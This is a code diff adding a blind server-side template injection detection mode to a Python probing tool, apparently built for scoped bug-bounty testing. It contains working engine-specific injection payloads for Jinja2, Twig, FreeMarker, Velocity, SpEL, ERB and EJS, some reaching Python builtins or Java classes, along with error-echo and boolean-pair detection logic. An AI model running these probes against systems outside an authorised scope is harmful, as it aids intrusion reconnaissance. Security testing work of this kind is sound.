@@ -8,6 +8,11 @@ then fingerprint the engine. Through Caido, scope-checked, BB header, paced (bin
   ssti-probe --post <url> --data 'a=1&b=x'      form POST params
   options: --account NAME (test account, bin/accounts) · --params a,b (only these) · --max N (endpoints, default 100)
            --out file (default findings/rce/ssti.jsonl)
+           --blind   also run the "Successful Errors" techniques (vladko312, PortSwigger Top 10 2025 #1) for SSTI that
+                     reflects nothing: (1) ERROR-ECHO — engine-specific expressions whose ERROR message contains
+                     "x<a*b>" (e.g. Jinja2 {% include "x" ~ (a*b) %} → TemplateNotFound x<product>); (2) BOOLEAN — ok/error
+                     pairs (1/(true) vs 1/(false)) per engine: a HIT needs two different pairs to split the same way twice
+                     (status or body size), compared after removing the reflected payload. Arithmetic/string logic only.
 
 Per param: 1 baseline + ~10 syntax probes ({{a*b}} ${a*b} <%= a*b %> #{a*b} *{a*b} [[${a*b}]] @(a*b) {a*b} …) and,
 on a hit, 1–3 fingerprint probes (Jinja2 vs Twig, FreeMarker vs Mako vs EL, ERB vs EJS …). A HIT = the product
@@ -39,7 +44,72 @@ def mkreq(method, url, params, data):
 
 def text(r): return r[2].decode("utf-8", "replace") if r and r[2] else ""
 
-def probe_param(method, url, base_params, p, out):
+# --- "Successful Errors" (vladko312 2025): error-echo + boolean error pairs. {A},{B} = random ints. Arithmetic only. ---
+ECHO = [("Jinja2", '{%% include "x" ~ (%d*%d) %%}'), ("Jinja2 (no loader)", '{{ cycler.__init__.__globals__.__builtins__.getattr("", "x" ~ (%d*%d)) }}'), ("Mako", '${getattr("", "x" + str(%d*%d))}'),
+        ("Twig>=1.41", '{{[0]|map(["xx", %d*%d]|join)}}'), ("Twig", '{%%include ["Y:/A:/", %d*%d]|join%%}'),
+        ("FreeMarker", '${("xx"+(%d*%d)?c)?new()}'), ("Velocity", '#set($hbx=%d*%d)#include("Y:/A:/$hbx")'),
+        ("SpEL/EL", '${T(java.lang.Integer).valueOf("x"+(%d*%d))}'), ("SpEL/EL #{}", '#{T(java.lang.Integer).valueOf("x"+(%d*%d))}'),
+        ("ERB (Ruby)", '<%%= File.read("Y:/A:/"+(%d*%d).to_s) %%>'), ("EJS (Node)", '<%%= ""["x"][(%d*%d).toString()] %%>')]
+GENERIC_ERR = [("{{", "{{(1/0).zxy.zxy}}"), ("${", "${(1/0).zxy.zxy}"), ("<%=", "<%= (1/0).zxy.zxy %>"), ("#{", "#{(1/0).zxy.zxy}")]
+# (engine, delimiter family, [(ok, error), (ok, error)])
+BOOL = [("Jinja2/Mako-like", "{{", [("{{ 1 / ('a'.join('bc') == 'bac') }}", "{{ 1 / ('a'.join('bc') == 'abc') }}"),
+                                   ("{{ 1 / ((3*4/2) == 6) }}", "{{ 1 / ((3*4/2) == 7) }}")]),
+        ("Twig", "{{", [("{{ 1 / ('2' + '3' == 5) }}", "{{ 1 / ('2' + '5' == 3) }}"), ("{{ 1 / (2 > 1) }}", "{{ 1 / (1 > 2) }}")]),
+        ("Mako", "${", [("${1 / ('a'.join('bc') == 'bac')}", "${1 / ('a'.join('bc') == 'abc')}"), ("${1 / (2 > 1)}", "${1 / (1 > 2)}")]),
+        ("FreeMarker", "${", [("${1/((1.0 == 1.0)?string('1','0')?eval)}", "${1/((1.0 == 0.1)?string('1','0')?eval)}"),
+                              ("${1/((2 > 1)?string('1','0')?eval)}", "${1/((1 > 2)?string('1','0')?eval)}")]),
+        ("SpEL/EL", "${", [("${T(java.lang.Integer).valueOf('1')/((1000000000+1000000000==2000000000)?1:0)+\"\"}",
+                            "${T(java.lang.Integer).valueOf('1')/((1000000000+2000000000==1000000000)?1:0)+\"\"}"),
+                           ("${1/((2 > 1)?1:0)}", "${1/((1 > 2)?1:0)}")]),
+        ("Velocity", "#", [('#if(false)#include("Y:/A:/true")#end', '#if(true)#include("Y:/A:/false")#end'),
+                           ('#set($o=1.0)#if($o.equals(0.1))#include("Y:/A:/xxx")#end', '#set($o=1.0)#if($o.equals(1.0))#include("Y:/A:/xxx")#end')]),
+        ("ERB (Ruby)", "<%=", [("<%= 1/(((2 + 3).to_s == '5')&&1||0) %>", "<%= 1/(((2 + 5).to_s == '3')&&1||0) %>"),
+                               ("<%= 1/(('2'.length == 1)&&1||0) %>", "<%= 1/(('1'.length == 2)&&1||0) %>")]),
+        ("EJS (Node)", "<%=", [('<%= [""][0 + !(typeof(1) + 2 == "number2")]["length"] %>', '<%= [""][0 + !(typeof(2) + 1 == "number2")]["length"] %>'),
+                               ('<%= [""][0 + !(parseInt("5x") == 5)]["length"] %>', '<%= [""][0 + !(parseInt("x5") == 5)]["length"] %>')])]
+
+def _sig(r, payload):
+    """status + body size with the reflected payload (raw / HTML-escaped / URL-encoded) removed."""
+    if r is None: return None
+    t = text(r)
+    for v in (payload, __import__("html").escape(payload), __import__("html").escape(payload, quote=False), urllib.parse.quote(payload)):
+        t = t.replace(v, "")
+    return (r[0], len(t))
+
+def _differ(x, y):
+    if x is None or y is None: return False
+    return x[0] != y[0] or abs(x[1] - y[1]) > max(20, 0.05 * max(x[1], y[1]))
+
+def blind(method, url, base_params, p, t0, r0):
+    params = dict(base_params); res = {"echo": [], "generic": [], "boolean": []}
+    a, b = random.randint(1201, 1999), random.randint(301, 899); prod = str(a * b)
+    for eng, tpl in ECHO:                                         # 1. error message echoes x<a*b>
+        params[p] = tpl % (a, b); t = text(mkreq(method, url, params, None))
+        if prod in t and prod not in t0:
+            i = t.index(prod); res["echo"].append({"engine": eng, "payload": params[p], "evidence": t[max(0, i - 80): i + 40]})
+    s0 = _sig(r0, "")
+    fams = set()
+    for fam, pl in GENERIC_ERR:                                   # 2. generic error probe per delimiter family
+        params[p] = pl; r = mkreq(method, url, params, None); sg = _sig(r, pl); t = text(r)
+        errs = [e for e, rx in ERRORS if re.search(rx, t) and not re.search(rx, t0)]
+        if _differ(sg, s0) or errs or re.search(r"ZeroDivision|division by zero|DivisionByZero|/ by zero|ArithmeticException", t):
+            fams.add(fam); res["generic"].append({"family": fam, "status": r[0] if r else None, "errors": errs})
+    fams |= {"#"} if fams else set()
+    for eng, fam, pairs in BOOL:                                  # 3. boolean pairs, only for families that reacted
+        if fam not in fams and fam != "#": continue
+        if fam == "#" and not fams: continue
+        splits = []
+        for ok, err in pairs:
+            params[p] = ok; so = _sig(mkreq(method, url, params, None), ok)
+            params[p] = err; se = _sig(mkreq(method, url, params, None), err)
+            if not _differ(so, se): splits = []; break
+            params[p] = err; se2 = _sig(mkreq(method, url, params, None), err)     # the error side must reproduce
+            if _differ(se, se2): splits = []; break
+            splits.append({"ok": ok, "error": err, "ok_sig": so, "error_sig": se})
+        if len(splits) == 2: res["boolean"].append({"engine": eng, "pairs": splits})
+    return res
+
+def probe_param(method, url, base_params, p, out, do_blind=False):
     a, b = random.randint(1201, 1999), random.randint(301, 899); prod = str(a * b)
     params = dict(base_params)
     params[p] = f"hbx{random.randint(10000, 99999)}"
@@ -78,13 +148,21 @@ def probe_param(method, url, base_params, p, out):
                       "razor": "Razor (.NET)", "smarty": "Smarty (PHP)", "dot": "doT.js", "velocity": "Velocity (Java)",
                       "dollar-dollar": "AngularJS-in-server / Jinja-like"}.get(h["syntax"], "")
     errs = sorted(set(errs))
+    bl = blind(method, url, base_params, p, t0, r0) if do_blind and not hits else None
+    if bl and not engine:
+        engine = (bl["echo"][0]["engine"] if bl["echo"] else bl["boolean"][0]["engine"] if bl["boolean"] else "")
     rec = {"url": url, "method": method, "param": p, "reflected": reflected,
-           "status": "HIT" if hits else "ERROR-SIG" if errs else "none", "engine": engine or (errs[0] if errs else ""),
-           "hits": hits, "error_engines": errs, "account": hbnet.ACCOUNT["name"] if hbnet.ACCOUNT else ""}
+           "status": "HIT" if hits else "ERROR-ECHO" if bl and bl["echo"] else "BOOLEAN" if bl and bl["boolean"] else "ERROR-SIG" if errs else "none", "engine": engine or (errs[0] if errs else ""),
+           "hits": hits, "error_engines": errs, "blind": bl, "account": hbnet.ACCOUNT["name"] if hbnet.ACCOUNT else ""}
     out.write(json.dumps(rec) + "\n"); out.flush()
     tag = rec["status"] if rec["status"] != "none" else ("reflected, not evaluated" if reflected else "not reflected (blind? → OOB)")
     print(f"  {tag:<30} {method} {p:<16} {url[:90]}" + (f"  engine: {rec['engine']}" if rec["engine"] else "")
           + (f"  syntax: {', '.join(h['syntax'] for h in hits)}" if hits else ""))
+    if bl:
+        for e in bl["echo"]: print(f"      ↳ ERROR-ECHO {e['engine']}: …{e['evidence'].strip()[:110]}…")
+        for g in bl["generic"]: print(f"      ↳ generic error probe reacted: {g['family']} (status {g['status']}{', ' + ', '.join(g['errors']) if g['errors'] else ''})")
+        for x in bl["boolean"]: print(f"      ↳ BOOLEAN {x['engine']}: 2/2 ok-vs-error pairs split, error side reproduced  e.g. ok={x['pairs'][0]['ok']}")
+        if not (bl["echo"] or bl["boolean"]): print("      ↳ blind techniques: nothing (try OOB: bin/oob + chapter 03)")
 
 def main(a):
     if not a or a[0] in ("-h", "--help"): print(__doc__); return
@@ -108,7 +186,7 @@ def main(a):
         for method, url, params in targets[:mx]:
             if not hbnet.host_ok(urllib.parse.urlsplit(url).hostname): print(f"  DENY {url}"); continue
             for p in params:
-                if not only or p in only: probe_param(method, url, params, p, out)
+                if not only or p in only: probe_param(method, url, params, p, out, "--blind" in a)
     print(f"[ssti-probe] {min(len(targets), mx)} endpoint(s) -> {outp}", file=sys.stderr)
 
 if __name__ == "__main__": main(sys.argv[1:])
